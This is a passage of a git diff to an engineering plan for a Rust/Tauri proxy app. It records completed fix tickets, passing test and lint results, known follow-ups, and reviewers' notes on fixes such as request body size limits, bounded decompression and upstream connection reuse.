+| PXC-03 | low | FX1 | The forwarder comment still says the raw path re-handshakes on every request; PXC2-R1 added connection reuse | done | 8263900 |
+| PXC-01 | medium | FX2 | The e2e cases required once PXC2-13 landed are missing: malformed JSON → 400 (PXC2-01) and /v1/responses/compact reaching /responses/compact (PXC2-07) | done | a629218, 7c19e29 |
+| CFG-01 | medium | FX3 | Env Undo writes back a different value: expanding values ($VAR, ${..}, leading ~) are restored as single-quoted literals, and plain assignments come back exported | done | 65b83b4 |
+| CFG-02 | medium | FX3 | Env deletion backs up the frontend's (possibly stale) values while the stale check only compares names, so the current value is deleted and Undo restores an old one | done | 0991382 |
+| DB-1 | medium | FX3 | Since DB2-07, a failing auto-backup stops all log pruning: no rollup, no stream-check cleanup and no vacuum, at startup or daily | done | 2546ca6 |
+| APP-01 | high | FX4 | A deep-link MCP config in URL-safe base64 shows an empty preview, but Import stays enabled and the backend installs the servers | done | a6c22cc |
+| FEP-1 | medium | FX4 | A null model entry typed in the JSON editor crashes the whole app because the FEP2-01 re-sync passes catalog entries to the field widgets without checking their shape | done | f78408f |
+| FEA-03 | low | FX4 | Code left dead by C28/C35: providersApi.onSwitched and the proxy.settings.toast.* locale keys | done | 791c253 |
+| FEP-3 | low | FX4 | The search match-count live region is created together with its first text, so screen readers may not announce the first result count | done | 3418115 |
+| SYN-1 | medium | FX5 | Symlinked skill folders in OpenClaw are still deleted after an import, so SYN2-05's replacement for the OpenClaw preselect only protects real directories | done | 372db22 |
+| SYN-2 | medium | FX5 | After a cloud download, a Copy-mode copy of a skill disabled on another device stays in the app (regression from the SYN2-R2 hash rule) | done | 8e8385e, 6f59c69 |
+| SYN-3 | medium | FX5 | A pending auto-sync retry still uploads right after a manual download, which the download's suppression was meant to block and which triggers false conflicts on other devices | done | 5312332 |
+| FTR-01 | medium | FX6 | Session usage is empty for proxied Gemini CLI sessions: the transcript import still drops rows that match any proxy row, so the FTR2-03 review fix rarely applies | done | 38efaaa |
+| QA-1 | low | FX6 | The registered-to-live-invoke guard misses is_proxy_running, which FEA2-03 left dead, and get_universal_provider, because their wrapper names collide with unrelated identifiers | done | b7cd51d |
+| X-1 | medium | FX7 | A non-stream response that succeeds upstream but fails to transform (finish_reason:error / error-in-200 from PXT2-01) writes no proxy_request_logs row and counts as a breaker success. The follow-up handed to PXC2-08 was never done. | done | c4466c5 |
+| DB-2 | low | FX8 | Gemini importer still advances its cursor past failed inserts, so a transient SQLite error can permanently drop the last messages of a session | done | 28fd9c9 |
+| FEA-02 | low | FX8 | Markdown transcript export: an unclosed raw-HTML block in a message still swallows every later message heading | done | 9e81923, 3b81ddf |
+| PXC-04 | low | FX8 | PXC2-13 adds 6 more ProxyServer::start callers that race with the non-serial http_client tests asserting the global proxy port | done | 3528fad |
+| SYN-4 | low | FX8 | Subscription quota queries still put raw upstream error bodies (e.g. HTML error pages tens of KB long) into usage error messages | done | 9e9185c |
+| DB-K1 | high | FX9 | get_request_detail always fails with 'ambiguous column name: created_at', so the usage request-detail view never loads | done | 50bd22f |
+| DB-K2 | medium | FX9 | Hourly usage trends ignore daily rollups, so a <=24 h window that fully covers a rolled-up day disagrees with the summary | done | e3c4548 |
+
+### Verification of the integrated branch
+
+Final checks on the integrated branch (merge `ed2bcd3`, after FX9), all passing:
+
+| Check | Result |
+|---|---|
+| `cargo fmt --check` | pass |
+| `cargo clippy --all-targets -- -D warnings` | pass |
+| `cargo clippy --target x86_64-pc-windows-gnu --all-targets -- -D warnings` | pass (Windows cross-check) |
+| `cargo test` (lib + all integration tests) | 3022 passed, 0 failed, 3 ignored (lib: 2838) |
+| `pnpm format:check` | pass |
+| `pnpm typecheck` | pass |
+| `pnpm test:unit` | 139 files, 1225 tests passed |
+| `pnpm build:renderer` | pass |
+
+The 3 ignored tests are the two S3 tests that need live credentials and one conformance fixture that waits
+on a future streaming ticket. The phase-1 caveat about `export_sql_returns_error_for_invalid_path` failing
+as root no longer applies: QA2-08 made it user-independent.
+
+This phase added guards that keep this state honest:
+- a SQL query oracle for the usage aggregates (DB2-01);
+- an MCP projection round-trip matrix across all six apps (CFG2-15);
+- a registered-command → live-invoke guard, added after removing 11 legacy Copilot commands and other dead
+  commands (QA2-01, QA2-02; tightened by QA-1);
+- root-safe, poison-tolerant Rust integration tests (QA2-08).
+
+The phase-1 module-reachability and locale-parity guards pass on all new code.
+
+### Known follow-ups (not in this phase)
+
+- **SVP-1:** the takeover-health cache goes stale when the backend changes routing outside the takeover
+  mutations, for example during startup restore or a Claude re-projection. The proxy toggle can then show
+  a false drift warning for up to one 30-second refetch. This is how SVP2-15's freshness model works.
+  Emitting a routing-changed event from those backend paths would close the gap.
+- **FEP-2:** the provider form's discard guard tracks DOM `input` events only. Model-list edits made only
+  with buttons or dropdowns (Add model, pick a fetched model, delete a row) do not mark the form dirty, so
+  closing the panel does not ask before discarding them. This is an acceptance gap of FEP2-13's guard, not a
+  regression.
+- **FTR-01:** Gemini proxy rows logged before this upgrade are claimed only when their session file is
+  re-synced.
+- **FEP2-04 (backlog):** the provider deep-link preview still decodes with plain `atob`, so a URL-safe
+  provider config shows no preview. The MCP preview was fixed in APP-01.
+- **resolve_chat_tool_slot:** the non-stream tool-slot resolver is O(n²) in the number of index-less tool
+  calls. Response size bounds it, but a hostile upstream could make it slow.
+- **Dead commands:** `is_proxy_running` and `get_universal_provider` are registered but have no live caller.
+  They are allow-listed in the IPC guard instead of being removed.
+- **MCP round trips:** the round-trip matrix documents every lossy cell as `FORMAT`, meaning the target
+  app's config format has no place for the field. No converter bug was found.
+- **Platform coverage:** Windows-only code (registry, rename and symlink fallbacks) was cross-compiled and
+  clippy-checked for `x86_64-pc-windows-gnu`, but not executed. macOS-only code was reviewed by reading
+  only.
+- **Translations:** a native speaker should review the new zh-TW and ja strings.
 
 ## Execution plan (lanes, batches, chains)
 
@@ -194,7 +355,7 @@ Batches in the same lane ran two at a time; `after` means the batch started from
 
 - Type: security · Priority: P2 · Effort: M · Review value 3/5, confidence 4/5 (evidence lens: revise, design lens: revise)
 - Reissued from phase-1 backlog ticket PXC-03
-- Batch: C01 (L1_pxc_handlers) · Status: planned
+- Batch: C01 (L1_pxc_handlers) · Status: done (review approved)
 - Files: `src-tauri/src/proxy/handlers.rs`, `src-tauri/src/proxy/error.rs`, `src-tauri/src/proxy/error_mapper.rs`, `src-tauri/src/proxy/content_encoding.rs`, `src-tauri/src/proxy/response_processor.rs`, `src-tauri/src/proxy/forwarder.rs`, `src-tauri/src/proxy/server.rs`
 
 **Problem.** server.rs:368 `.layer(DefaultBodyLimit::max(200 * 1024 * 1024))` only affects axum extractors that call `RequestExt::with_limited_body` (Bytes/Json/String; axum-core 0.4.5 ext_traits/request.rs:322-337). Every proxy handler takes the raw `axum::extract::Request` (whose FromRequest impl returns the request untouched) and calls `body.collect().await` itself, so the limit is never applied and a client can stream an unbounded body into memory. Call sites: handlers.rs:169-175 (Claude + Claude Desktop), 700-708 (chat completions), 790-798 (responses), 905-913 (responses/compact) and 1731-1744 (Gemini). Client mistakes are reported as server faults: read and parse errors map to `ProxyError::Internal(format!("Failed to parse request body: {e}"))` (handlers.rs:172/175 and the same at the other sites), which `IntoResponse` turns into HTTP 500 (error.rs:180-182); CLIs treat 5xx as a retryable server error and re-send the same malformed body. (These errors return before `RequestContext::new`, so nothing is logged or counted against a provider today; that must stay true.) Malformed JSON should be a 400 `InvalidRequest` (error.rs:60, already mapped to 400 at error.rs:172 / error_mapper.rs:50). Gemini (handlers.rs:1738-1744) maps an empty body to `Value::Null` (needed for GET /v1beta/models) and an invalid non-empty body to the same 500. Decompression is unbounded: `decompress_single` (content_encoding.rs:31-66) uses `read_to_end`, `BrotliDecompress` and `zstd::stream::decode_all` with no cap. `decompress_body` (content_encoding.rs:75) runs on client-controlled `Content-Encoding` request bodies via `decode_codex_request_body` (handlers.rs:648-685, call at :663), on non-streaming upstream responses in `read_decoded_body` (response_processor.rs:114), and in the 2xx error-envelope validators `validate_codex_anthropic_success_response` / `validate_responses_success_response` (forwarder.rs:1741 and :1766), so a few-KB gzip/zstd bomb expands to gigabytes in RAM. Phase-1 A2-01 added the bounded `decompress_body_prefix` (content_encoding.rs:107-137, `reader.take(max)`), but only the error-body path uses it. The stacked-coding branch of `decompress_body_prefix` (content_encoding.rs:114-117, `let mut decompressed = decompress_body(content_encoding, body).ok().flatten()?; decompressed.truncate(max);`) also decodes the whole body unbounded before truncating, so even the 'bounded' error-body path is unbounded for `Content-Encoding: gzip, zstd`.
@@ -220,12 +381,17 @@ Batches in the same lane ran two at a time; `after` means the batch started from
 
 **Review notes.** Both lenses revised with the same corrections (Gemini maps only an empty body to Null; parse errors return before RequestContext so nothing is logged/counted today; two more unbounded decompress_body callers at forwarder.rs:1741/1766). Merged: evidence problem text (axum-core detail), design proposal/ACs, plus codex_proxy_error_code arm. Reconciler addition (verified content_encoding.rs:114-117): the stacked-coding branch of decompress_body_prefix calls the unbounded decompress_body, so it is bounded here too.
 
+**Implementation outcome.** done (review approved) — batch C01; commits 1136b90.
+
+- Implementer: Adds ProxyError::PayloadTooLarge (413, cc_switch_payload_too_large), read_request_body (Limited, 200 MiB), parse_json_body (400) and parse_gemini_body (empty body becomes Null), used in all 5 preambles. decompress_body_with_limit replaces decompress_body and is now used for the Codex request body (413), read_decoded_body (256 MiB cap, ForwardFailed) and both forwarder validators (fall back to raw bytes). Deviation: for stacked codings, decompress_body_prefix now chains streaming decoders, and deflate inside a chain is chosen by sniffing the zlib header. I did not use decompress_body_with_limit(.., max) there because capping each stage at a small max broke the existing stacked-prefix test.
+- Reviewer: No defects. All 5 preambles use read_request_body (Limited, 200 MiB, 413) and parse_json_body or parse_gemini_body (400), and none of the old Internal("Failed to read/parse request body") calls are left. Errors still return before RequestContext::new, and a handler-level test checks that no log row is written and no breaker is created. PayloadTooLarge maps to 413 in IntoResponse and error_mapper and to cc_switch_payload_too_large in the Codex error code. In the forwarder it falls under the NonRetryable catch-all. decompress_body_with_limit caps every stage with take(max+1). read_decoded_body returns ForwardFailed over 256 MiB, and the validators fall back to the raw bytes. The implementer replaced the stacked branch of decompress_body_prefix with a chain of streaming decoders that sniffs the zlib header for deflate. I accept that deviation: it is bounded and better than capping each stage. One gap: the 400/413 cases in server_e2e_tests are not added, because PXC2-13 landed on the integration branch after this batch's base. See integrator_notes.
+
 #### PXC2-06
 
 **Stop stripping underscore-prefixed keys from tool-call payloads and do private-key filtering plus canonicalization in one in-place pass**
 
 - Type: fix · Priority: P2 · Effort: S · Review value 4/5, confidence 4/5 (evidence lens: accept, design lens: accept)
-- Batch: C04 (L1_pxc_handlers) · Status: planned
+- Batch: C04 (L1_pxc_handlers) · Status: done (review added fixes)
 - Files: `src-tauri/src/proxy/body_filter.rs`, `src-tauri/src/proxy/json_canonical.rs`, `src-tauri/src/proxy/forwarder.rs`
 
 **Problem.** Every upstream request body goes through `prepare_upstream_request_body` (forwarder.rs:3258-3260): `canonicalize_value(filter_private_params_with_whitelist(request_body, &[]))`, called at forwarder.rs:1244/1252. `filter_recursive_with_whitelist` (body_filter.rs:74-117) removes every key that starts with `_` at any depth (`if key.starts_with('_') && !whitelist.contains(..) && !is_schema_name_map`, :87-89). The only exemption is the direct children of `properties`/`patternProperties`/`definitions`/`$defs` (`path.last()`, :82). This corrupts user and tool data. Anthropic `tool_use.input` objects in the conversation history, Gemini `functionCall.args` / `functionResponse.response`, and JSON-schema `default`/`enum`/`const` values lose keys such as `_id` or `_links`. For example, an MCP Mongo tool called with `{"_id":"65f.."}` is sent upstream as `{}`, so the model sees a different history than it produced and the prompt-cache prefix differs from what the client sent. It is also wasteful on the hottest path. `path.push(key.clone())` (:94) allocates a String for every key of every request although only `path.last()` is read. The tree is then rebuilt a second time by `canonicalize_value` (json_canonical.rs:6-21), which collects every map into a Vec, sorts it and re-inserts. The whitelist is always empty in production.
@@ -245,12 +411,17 @@ Batches in the same lane ran two at a time; `after` means the batch started from
 
 **Review notes.** Both lenses accepted. Real data corruption of tool history (`_id`, `_links`) on the most common path plus a hot-path win; serde_json 1.0.149 preserve_order sort_all_objects gives the same byte order. Design lens's tightened Ctx/opaque rules adopted. Only edits prepare_upstream_request_body in forwarder.rs (PXC2-09 changes the surrounding body flow in forward()).
 
+**Implementation outcome.** done (review added fixes) — batch C04; commits 24fcd23; review fixes 07bf397.
+
+- Implementer: body_filter.rs now has an in-place, single-pass `strip_private_keys` (Map::retain plus a Ctx enum: Normal / NormalWithOpaque / SchemaNameMap / Opaque) that keeps tool_use/server_tool_use/mcp_tool_use `input`, `functionCall.args` (also `function_call`), `functionResponse.response` (also `function_response`) and the values of default/examples/const/enum unchanged. `canonicalize_value` is replaced by `canonicalize_in_place` (`sort_all_objects`), and forwarder tests compare byte-for-byte against a copied `legacy_prepare` on Claude, Codex and Gemini fixtures. Deviations: I dropped the always-empty whitelist API, so its 3 tests were replaced with opaque-case tests. Inside schema name maps, child values follow the old path rule (a property literally named `properties` and so on stays a name map) so bodies without opaque sections stay byte-identical.
+- Reviewer: No defects found. I checked the new Ctx-based strip_private_keys against the old path rule case by case: Normal, SchemaNameMap, NormalWithOpaque, and arrays inheriting their parent's context. Outside opaque sections (tool_use/server_tool_use/mcp_tool_use input, functionCall/function_call args, functionResponse/function_response response, and default/examples/const/enum values) it behaves the same as the old code. The filter now runs after transform_request, so tool_use input that has already been converted to OpenAI arguments strings or to Gemini functionCall.args is kept. sort_all_objects in serde_json 1.0.149 with preserve_order calls IndexMap::sort_unstable_keys, which matches the old byte-wise sort because keys are unique, and Map::retain keeps order. The debug log only collects removed key names when log_enabled!(Debug) is true, there is no per-key path String, and the old whitelist API and canonicalize_value have no other callers. One weakness: byte-compatibility had only been shown on 3 fixtures. I added a deterministic differential test that runs 2000 generated bodies through both the old and new code. Its key pool includes input, args, response and the schema name-map keys, and it asserts that both the strip rule and the keep rule actually fire. To show the test can fail, I temporarily made 'input' opaque outside tool_use blocks and the test failed; the change was then reverted.
+
 #### PXC2-13
 
 **Add server-level end-to-end loopback tests that drive the real ProxyServer router, handlers, forwarder and usage logging against mock upstreams**
 
 - Type: test · Priority: P2 · Effort: M · Review value 3/5, confidence 4/5 (evidence lens: revise, design lens: revise)
-- Batch: C04 (L1_pxc_handlers) · Status: planned
+- Batch: C04 (L1_pxc_handlers) · Status: done (review approved)
 - Files: `src-tauri/src/proxy/server_e2e_tests.rs`, `src-tauri/src/proxy/mod.rs`, `src-tauri/src/proxy/forwarder.rs`
 
 **Problem.** The only end-to-end-ish coverage of the proxy is the forwarder-level `mod loopback_tests` (forwarder.rs:5431-, with `MockRoute`/`MockHits`/`spawn_mock_upstream` at ~5445-5520). It calls the forwarder directly. Nothing exercises the HTTP surface: the axum router in `ProxyServer::build_router` (server.rs ~300-370), the manual hyper accept loop with header-case peeking (server.rs:141-205), the handlers' body preambles, the response processing and usage-row writing for a request arriving over TCP. server.rs has no tests at all. Regressions in routing (e.g. the Gemini `any(..)` routes at server.rs:363-366), header-case capture or streaming passthrough would only be caught manually.
@@ -270,13 +441,18 @@ Batches in the same lane ran two at a time; `after` means the batch started from
 
 **Review notes.** Both lenses revised and agree not to move the mock helpers (PXC2-04/05/12 extend that mock in parallel; widen visibility to pub(crate) instead). Disagreement on the PXC2-01 dependency: design wins (tests are the design lens's call) - dependency dropped, test (e) replaced with Gemini GET /v1beta/models; PXC2-01 adds its 400/413 e2e cases if this lands first. Kept the evidence lens's settings-store requirement. Verified no test drives ProxyServer over TCP today.
 
+**Implementation outcome.** done (review approved) — batch C04; commits ad84769.
+
+- Implementer: New `proxy/server_e2e_tests.rs` (registered with `#[cfg(test)]` in mod.rs) adds 6 `#[serial]` TempHome tests that drive the real ProxyServer over TCP: Claude non-streaming (auth header, mapped model, body passthrough, usage row), Claude SSE passthrough with `first_token_ms`, failover where A returns 500 and B returns 200 (A's breaker shows failed_requests == 1), /health, unknown-route 404, and Gemini GET /v1beta/models with an empty body. In forwarder.rs only visibility changed (`tests`, `loopback_tests` and the mock helpers it uses widened to `pub(crate)`); a small header-recording upstream lives in the new file because MockHits does not capture headers, and a one-time NO_PROXY prepend plus shared-client rebuild keeps the Gemini reqwest path on loopback.
+- Reviewer: No defects found. There are 6 #[serial] TempHome tests that drive the real ProxyServer over TCP on 127.0.0.1 and cover cases a through e from the spec: an auth header check plus a check that the client's placeholder credential does not reach the upstream, the mapped model, byte-identical body passthrough, usage rows with token counts and first_token_ms, breaker failed_requests == 1, /health, two 404 routes, and Gemini GET with an empty body. The forwarder changes only widen visibility, and the mock helpers were not moved. The Claude path uses the raw hyper client, which only honours an explicit global proxy URL, and the test asserts that URL is None. For the reqwest/Gemini path the test adds 127.0.0.1 to the front of NO_PROXY once and rebuilds the shared client, the same approach coding_plan.rs and sync_protocol.rs already use. The e2e suite passed 3 runs in a row with --test-threads=1, and it also passed inside the full parallel lib suite.
+
 #### PXC2-07
 
 **Deduplicate handlers.rs: merge the Responses/compact handlers and share body-timeout, SSE-header and rebuilt-JSON-response helpers**
 
 - Type: refactor · Priority: P2 · Effort: M · Review value 2/5, confidence 4/5 (evidence lens: accept, design lens: revise)
 - Reissued from phase-1 backlog ticket PXC-12
-- Batch: C02 (L1_pxc_handlers) · Status: planned
+- Batch: C02 (L1_pxc_handlers) · Status: done (review approved)
 - Files: `src-tauri/src/proxy/handlers.rs`, `src-tauri/src/proxy/response_processor.rs`
 - Depends on: PXC2-01
 
@@ -297,13 +473,18 @@ Batches in the same lane ran two at a time; `after` means the batch started from
 
 **Review notes.** Evidence lens accepted the original (incl. merge_tool_call_delta step), design lens revised to drop that step. Design wins: rev_PXT.json shows PXT2-16 moves merge_tool_call_delta out of handlers.rs and owns its in-place append, so keeping it here would create a move/edit conflict. Took the evidence lens's relaxed AC1 (no unit seam for the endpoint string) with an optional e2e case. Pure maintainability value.
 
+**Implementation outcome.** done (review approved) — batch C02; commits 75a7513.
+
+- Implementer: handle_responses_endpoint(.., endpoint) now serves /responses and /responses/compact for Codex and Grok Build. non_streaming_body_timeout() (response_processor.rs) replaces all 5 timeout copies, and sse_response_headers()/build_rebuilt_json_response() replace the copied blocks. Non-test code in handlers.rs shrank by 170 lines (1991 to 1821); the whole file went from 2307 to 2197 lines because tests were added. The rebuilt JSON response is now built directly with exactly one Content-Type, so the builder's Internal error path is gone; the serialize error is still a TransformError. merge_tool_call_delta is untouched, and the optional /responses/compact e2e case was skipped because PXC2-13 has not landed.
+- Reviewer: No defects found. The old handle_responses_for_app and handle_responses_compact_for_app were identical except for the endpoint string (checked with diff against the base). handle_responses_endpoint now takes the endpoint as a parameter, and all four public entry points pass the right string: /responses and /responses/compact for both Codex and Grok Build. build_rebuilt_json_response behaves the same as the old blocks: it strips the same entity and hop-by-hop headers, keeps multi-valued headers, sets exactly one application/json Content-Type and still returns TransformError on serialize failure. The Internal error path is gone only because the response is no longer built through a fallible builder, so nothing reachable was lost. grep finds no body-timeout expression, SSE header map or rebuilt-JSON block left in handlers.rs. Line count: the non-test code of handlers.rs went from 1991 to 1821 lines (170 fewer), which meets the 150-line target. The whole file shrank less (2307 to 2197) because the test plan's new tests were added to it. No existing handlers test was removed or changed; the module now has 18 tests, not the 49 the spec quotes, because PXT2-16 moved the aggregator tests out earlier. Skipping the optional /v1/responses/compact e2e case is justified: PXC2-13 (ad84769) is not an ancestor of this branch.
+
 #### PXC2-04
 
 **Report mid-stream upstream errors and stream idle timeouts to the circuit breaker and provider health**
 
 - Type: fix · Priority: P2 · Effort: M · Review value 4/5, confidence 3/5 (evidence lens: revise, design lens: revise)
 - Reissued from phase-1 backlog ticket PXC-16
-- Batch: C02 (L1_pxc_handlers) · Status: planned
+- Batch: C02 (L1_pxc_handlers) · Status: done (review approved)
 - Files: `src-tauri/src/proxy/forwarder.rs`, `src-tauri/src/proxy/response_processor.rs`, `src-tauri/src/proxy/handlers.rs`, `src-tauri/src/proxy/provider_router.rs`
 - Depends on: PXC2-07
 
@@ -328,12 +509,17 @@ Batches in the same lane ran two at a time; `after` means the batch started from
 
 **Review notes.** Both lenses revised consistently: all four streaming paths already go through create_logged_passthrough_stream (one new parameter, carried in ForwardResult like connection_guard); 'final attempt' wording dropped (defer whenever the response is SSE). The evidence lens required that SSE results consumed by aggregation paths still record success; the design lens solved it with attach()/unattached-Drop-records-success, which is adopted. Verified release_permit_neutral (provider_router.rs:182) is async, so Drop must spawn via Handle::try_current. High failover-quality value; intricate, hence confidence 3.
 
+**Implementation outcome.** done (review approved) — batch C02; commits 1340d8c.
+
+- Implementer: Added StreamHealthReporter and the new ForwardResult.stream_health field. SSE results now record breaker success or failure when the stream ends, inside create_logged_passthrough_stream (new last parameter, passed through all 4 call sites). A client drop records nothing and only releases a held HalfOpen permit, and a reporter that is never attached records success on drop. Addition to the spec: the format converters turn upstream transport errors into in-band error events and then end cleanly, so the three transform paths now wrap the upstream stream with observe_upstream_errors() to still record the failure; the reporter shares its state through an internal Arc for this. provider_router.rs needed no change, and the stream conformance harness does not apply because converter output is unchanged.
+- Reviewer: No defects found. I checked every consumer of ForwardResult: there are 4 forward_with_retry call sites, and all of them pass stream_health on, either to process_response/handle_streaming or to the Claude and Codex transform helpers. None of those paths has an await or early return between creating the reporter and calling create_logged_passthrough_stream, so the reporter cannot be dropped too early. finish_attempt_success and process_response use the same is_sse check, so a reporter is created only for responses that the SSE path will handle. Aggregation, error-status and non-SSE paths drop the reporter without attaching it, which records success and so keeps the old header-time behaviour. The observe_upstream_errors wrapper is needed: the converters, for example create_anthropic_sse_stream, turn an upstream Err into an in-band error event and then end cleanly. Its at-most-once Arc state behaves correctly whichever of the observer, the passthrough or Drop reports first. Every acceptance criterion is covered by a test that asserts it: loopback tests for upstream drop, 1 s idle timeout, a completed stream, SSE consumed without passthrough, and a JSON answer to a streaming request; unit tests for client drop with the HalfOpen permit released and for report-once. I ran the 11 new tests 3 more times and they passed every time (about 1 s per run).
+
 #### PXC2-R1
 
 **Reuse upstream connections on the native-Claude raw path instead of a fresh TCP+TLS handshake per request**
 
 - Type: perf · Priority: P2 · Effort: L · Review value 4/5, confidence 3/5 (evidence lens: n/a, design lens: accept)
-- Batch: C05 (L1_pxc_handlers) · Status: planned
+- Batch: C05 (L1_pxc_handlers) · Status: done (review approved)
 - Files: `src-tauri/src/proxy/hyper_client.rs`
 
 **Problem.** `send_raw_request` (hyper_client.rs:404-470) opens a new `tokio::net::TcpStream::connect((host, port))` (or a new CONNECT tunnel via `connect_via_proxy`) and a new TLS handshake (`global_tls_connector().connect(server_name, stream)`, :444-458) for EVERY request, then hands the stream to a one-shot hyper client connection in `do_hyper_response` (:734-770) whose `SendRequest` is dropped after the response, so the connection is never reused (grep: no pool/keep-alive logic in hyper_client.rs). forwarder.rs:1592-1595 routes every Anthropic-format Claude / Claude Desktop provider through this path (`should_preserve_exact_header_case`, forwarder.rs:2914-2929: everything except Codex/Gemini adapters, Copilot and Codex OAuth), and its own comment acknowledges the cost for the other routes ("避免 raw TCP/TLS path 每次请求都重新握手"). Each Claude Code request through the proxy therefore pays TCP 1-RTT + TLS 1-RTT (+1 RTT CONNECT with an upstream proxy) before the request is even sent - roughly 0.3-0.9 s added to time-to-first-token per agent step for overseas relays (150-300 ms RTT), on the proxy's most-used path. The real CLI keeps connections alive, so per-request handshakes also make the proxied traffic less like the client it imitates.
@@ -357,13 +543,18 @@ Batches in the same lane ran two at a time; `after` means the batch started from
 
 **Review notes.** New ticket from the design lens; evidence lens did not see it, so the reconciler verified it at HEAD: send_raw_request (hyper_client.rs:404-470) connects TCP (+CONNECT) and TLS per request and do_hyper_response (734-770) drops the SendRequest after one response; forwarder.rs:1592 routes every Anthropic-format Claude/Claude Desktop provider (should_preserve_exact_header_case, 2914-2929) through it, while the reqwest branch comment (1593-1594) acknowledges the handshake cost. Added correctness requirements: fully_written only after flush, one safe retry on a stale reused connection, proxy-aware pool key, no truncation on pool overflow. High latency value for remote relays; effort L and connection-reuse races keep confidence at 3.
 
+**Implementation outcome.** done (review approved) — batch C05; commits 180772f.
+
+- Implementer: In hyper_client.rs, WriteFilter is replaced by RawSubstitutingIo plus a RawSlot that writes the armed raw bytes in place of hyper's placeholder request. There is a new per-(scheme, host, port, proxy URL) pool: at most 8 connections per key, each dropped once closed or after 30s with no reads, plus a RAW_POOL_ENABLED kill switch. A request counts as written only after write and flush, which keeps the PXC-02 BeforeWrite/AfterWrite split. A reused connection that fails before write is retried once on a fresh connection. Beyond the spec: idle age is measured from the last byte read, not from when the connection was pooled, so long streams are not expired right away. Requests sending `Connection: close` and early replies are not pooled.
+- Reviewer: No defects found, so nothing was fixed. I checked the code against hyper 1.8.1, tokio-rustls 0.26.4 and rustls 0.23.37.  Write handling: RawSubstitutingIo reports hyper's placeholder as consumed only after every raw byte is accepted, so hyper never sees a partial write as done. fully_written is set only after the next successful poll_flush, which keeps PXC-02's write+flush boundary on TLS too. No write-vectored override is needed: TokioIo uses hyper's flatten strategy, so each write is one contiguous buffer.  Reuse: a pooled connection is reused only once SendRequest::is_ready() is true, and hyper only reports that after the previous body is fully read. A stale connection whose close was not yet seen is caught in hyper's poll_read before the write. The queued request is then cancelled, reported as BeforeWrite, and retried on a fresh connection.  Other checks: the pool key includes the full proxy URL and has no Debug, so credentials cannot be logged. No lock is held across an await, and the pool lock and slot lock are never taken in opposite orders. Early replies and requests sending `Connection: close` are not pooled. The forwarder strips client Content-Length and Transfer-Encoding headers and protects them from overrides, so request framing stays exact on reused connections.  Every acceptance criterion has a test that asserts it.  Two minor points, not changed: (1) If the send future is dropped mid-upload (timeout or client abort), hyper keeps flushing the request, and a TLS shutdown can push out up to about 64KB that rustls has buffered. A request cancelled near the end of its upload can therefore still complete upstream. The old code only discarded that buffered part; data already in the kernel send buffer went out either way, so the extra risk is small. (2) If a body is dropped while its remaining bytes are already buffered, hyper drains them in one poll and keeps the connection. That is safe because the connection is at a message boundary.
+
 #### PXC2-10
 
 **Stop the SSE usage collector from parsing and retaining every chunk, and measure first_token_ms from the first data event**
 
 - Type: perf · Priority: P2 · Effort: M · Review value 3/5, confidence 4/5 (evidence lens: accept, design lens: revise)
 - Reissued from phase-1 backlog ticket PXC-08
-- Batch: C03 (L1_pxc_handlers) · Status: planned
+- Batch: C03 (L1_pxc_handlers) · Status: done (review approved)
 - Files: `src-tauri/src/proxy/response_processor.rs`, `src-tauri/src/proxy/handler_config.rs`
 - Depends on: PXC2-04
 
@@ -385,13 +576,18 @@ Batches in the same lane ran two at a time; `after` means the batch started from
 
 **Review notes.** Evidence lens accepted, design lens revised. Both verified the loose filters (handler_config.rs:46-60) and per-chunk parse+push into a tokio Mutex. Design wins on the retention policy: from_gemini_stream_chunks takes modelVersion from the first chunk and the openai/codex model extractors fall back to the first event with a model, so LastOnly would lose data; FirstAndLast (<= 2 events) keeps parity. The first-data-event TTFT timestamp must land with the filter change, otherwise first_token_ms gets worse for streams that currently match on usage:null.
 
+**Implementation outcome.** done (review approved) — batch C03; commits 7343e58.
+
+- Implementer: Added has_non_null_json_field (lexical check that ignores escaped quotes and prefixed/suffixed keys) and used it in the OpenAI, Codex and Gemini filters; the Codex filter keeps its three terminal-event checks. SseUsageCollector now takes a pub UsageRetention (All for Claude; FirstAndLast for OpenAI chat, Codex and Gemini), carried as a new UsageParserConfig.usage_retention field; it uses std Mutex + OnceLock, push/finish are synchronous, and first_token_ms comes from mark_first_data_event (first non-empty, non-[DONE] data line). Parity tests ran first on the old code and gave the same hard-coded TokenUsage and model values; the retention counts and the 50 ms-sleep TTFT test are also covered.
+- Reviewer: No defects found. I checked parity myself: I put the new fixtures and the collect helper on BASE 1340d8c, adapted to the old 3-argument API, and ran them. Claude, OpenAI with and without usage:null, Codex and Gemini gave the same TokenUsage and model values the new tests hard-code. On BASE the OpenAI TTFT test gave first=205ms with latency=257ms, so the new assertion (first_token_ms + 150 <= latency) fails on the old code and passes on the new one. The FirstAndLast retention keeps what each parser needs: OpenAI takes the last non-null usage event, Codex takes the last terminal event, and Gemini takes usage from the last chunk and modelVersion from the first. Claude keeps All. No tokio::sync::Mutex is left in the collector, push and finish are sync, and no lock is held across an await. mark_first_data_event fires on the first non-empty, non-[DONE] data line before the chunk is yielded. The SseUsageFinishGuard drop now calls finish inline when a runtime is present, which is safe because the callback only parses and calls tokio::spawn. has_non_null_json_field cannot panic on external data. Residual edge, not fixed: an OpenAI-compatible stream that sends usage:null in content chunks and omits "model" from its final usage chunk now falls back to the outbound or request model instead of the first chunk's model. Nit: has_non_null_json_field steps forward with start+1, so a non-ASCII field argument would panic; every caller passes an ASCII literal.
+
 #### PXC2-08
 
 **Unify usage-row writing, honor enable_logging for failed requests, truncate stored error text, and move request-log INSERTs off the async runtime**
 
 - Type: refactor · Priority: P2 · Effort: M · Review value 3/5, confidence 4/5 (evidence lens: accept, design lens: accept)
 - Reissued from phase-1 backlog ticket PXC-13
-- Batch: C03 (L1_pxc_handlers) · Status: planned
+- Batch: C03 (L1_pxc_handlers) · Status: done (review approved)
 - Files: `src-tauri/src/proxy/handlers.rs`, `src-tauri/src/proxy/response_processor.rs`, `src-tauri/src/proxy/usage/logger.rs`
 - Depends on: PXC2-07
 
@@ -413,13 +609,18 @@ Batches in the same lane ran two at a time; `after` means the batch started from
 
 **Review notes.** Both lenses accepted (verified: synchronous lock_conn+INSERT in log_forward_error handlers.rs:2342-2369, ignores enable_logging, stores the <=64 KiB upstream body; handlers::log_usage duplicates log_usage_internal). Took the design lens's proposal (resolve_pricing_config stays async, only the sync INSERT moves to spawn_blocking with an owned Arc<Database>; six call sites listed). Reconciler fixed the test plan, which still referenced the candidate's spawn_log_error: added a plain-value helper because RequestContext cannot be constructed in handlers tests.
 
+**Implementation outcome.** done (review approved) — batch C03; commits 5d4489b, 7327678.
+
